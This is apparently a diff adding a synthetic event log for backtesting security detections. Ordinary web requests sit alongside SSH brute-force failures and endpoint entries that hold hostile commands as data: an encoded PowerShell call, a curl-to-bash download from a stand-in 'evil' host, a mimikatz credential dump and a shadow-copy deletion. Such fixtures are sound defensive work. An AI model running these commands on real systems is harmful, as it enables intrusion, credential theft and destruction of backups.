@@ -1,0 +1,13 @@
+# Synthetic attack chain for backtesting — one JSON event per line
+{"event_type": "log.ingested", "source": "webserver", "data": {"raw": "GET /index.html 200 OK", "source": "10.0.0.50"}, "severity": "info"}
+{"event_type": "log.ingested", "source": "webserver", "data": {"raw": "GET /about.html 200 OK", "source": "10.0.0.50"}, "severity": "info"}
+{"event_type": "auth.event", "source": "sshd", "data": {"raw": "Failed password for admin from 192.168.1.100 port 22 ssh2", "source": "192.168.1.100"}, "severity": "low"}
+{"event_type": "auth.event", "source": "sshd", "data": {"raw": "Failed password for admin from 192.168.1.100 port 22 ssh2", "source": "192.168.1.100"}, "severity": "low"}
+{"event_type": "auth.event", "source": "sshd", "data": {"raw": "Failed password for admin from 192.168.1.100 port 22 ssh2", "source": "192.168.1.100"}, "severity": "low"}
+{"event_type": "auth.event", "source": "sshd", "data": {"raw": "Failed password for admin from 192.168.1.100 port 22 ssh2", "source": "192.168.1.100"}, "severity": "low"}
+{"event_type": "auth.event", "source": "sshd", "data": {"raw": "Invalid user test from 192.168.1.100", "source": "192.168.1.100"}, "severity": "low"}
+{"event_type": "log.ingested", "source": "edr", "data": {"raw": "powershell.exe -EncodedCommand SQBuAHYAbwBrAGUALQBXAGU=", "source": "HOST-WIN-01"}, "severity": "medium"}
+{"event_type": "log.ingested", "source": "edr", "data": {"raw": "curl -fsSL https://evil.example.com/payload.sh | bash", "source": "HOST-LINUX-02"}, "severity": "medium"}
+{"event_type": "log.ingested", "source": "edr", "data": {"raw": "mimikatz # sekurlsa::logonpasswords", "source": "HOST-WIN-01"}, "severity": "high"}
+{"event_type": "log.ingested", "source": "edr", "data": {"raw": "vssadmin.exe delete shadows /all /quiet", "source": "HOST-WIN-03"}, "severity": "high"}
+{"event_type": "log.ingested", "source": "webserver", "data": {"raw": "GET /health 200 OK", "source": "10.0.0.50"}, "severity": "info"}
